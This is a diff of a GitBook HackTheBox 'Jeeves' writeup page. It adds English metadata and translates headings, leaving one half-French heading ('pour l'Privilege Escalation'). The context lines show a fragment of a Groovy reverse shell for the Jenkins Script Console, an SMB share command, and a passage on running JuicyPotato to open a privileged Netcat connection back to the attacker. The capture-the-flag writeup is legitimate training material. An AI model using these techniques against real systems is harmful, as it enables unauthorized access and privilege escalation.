@@ -1,9 +1,27 @@
 ---
+description: >-
+  Jeeves HackTheBox Medium Windows machine writeup covering Jenkins exploitation (Groovy Script Console), Breaking KeePass, PassTheHash (Psexec), and RottenPotato (SeImpersonatePrivilege), with practical commands, foothold analysis, and privilege escalation notes.
 icon: windows
+layout:
+  width: default
+  title:
+    visible: true
+  description:
+    visible: false
+  tableOfContents:
+    visible: true
+  outline:
+    visible: true
+  pagination:
+    visible: false
+  metadata:
+    visible: true
+  tags:
+    visible: true
+  actions:
+    visible: true
 ---
-
-# Jeeves HackTheBox (compte-rendu)
-
+# Jeeves HackTheBox Writeup
 {% embed url="https://app.hackthebox.com/machines/114" %}
 
 {% hint style="warning" %}
@@ -160,7 +178,7 @@ Process p=new ProcessBuilder(cmd).redirectErrorStream(true).start();Socket s=new
 
 <figure><img src="../../../.gitbook/assets/image (913).png" alt=""><figcaption></figcaption></figure>
 
-## **Élévation de privilèges**
+## **Privilege Escalation**
 
 ## **Méthode 1 : Crackage du fichier Keepass**
 
@@ -278,7 +296,7 @@ smbserver.py share $(pwd) -smb2support
 
 <figure><img src="../../../.gitbook/assets/{061A85D2-FCDB-4478-AE90-B9D23EC15D76}.png" alt=""><figcaption></figcaption></figure>
 
-**Exécution de JuicyPotato pour l’Élévation de Privilège**
+**Exécution de JuicyPotato pour l’Privilege Escalation**
 
 Nous allons maintenant exécuter JuicyPotato pour obtenir une session privilégiée. La commande suivante lance JuicyPotato, qui exécute `cmd.exe` avec des privilèges élevés et initie une connexion vers notre machine d'attaque via Netcat :
 
